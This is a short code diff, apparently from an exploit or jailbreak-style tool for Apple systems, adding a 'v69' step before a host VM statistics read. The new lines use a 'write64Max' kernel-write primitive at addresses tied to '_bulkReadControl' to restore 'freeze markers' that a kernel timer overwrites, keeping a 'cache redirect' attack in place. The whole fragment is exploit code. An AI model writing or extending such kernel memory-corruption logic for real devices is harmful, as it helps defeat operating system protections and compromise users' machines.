@@ -4586,6 +4586,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
+        // v69: re-freeze the cache right before the read.
+        // The kernel's timer overwrites the freeze markers after a
+        // few hundred ms, breaking the cache redirect.  Two cheap
+        // write64_max restore them in <20 ms total.
+        if (didRetarget && !_bulkReadAckReady) {
+            NSError *rfErr = nil;
+            [self write64MaxAtAddress:_bulkReadControl
+                                value:UINT64_MAX error:&rfErr];
+            [self write64MaxAtAddress:_bulkReadControl + 8
+                                value:0x100 error:&rfErr];
+        }
+
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
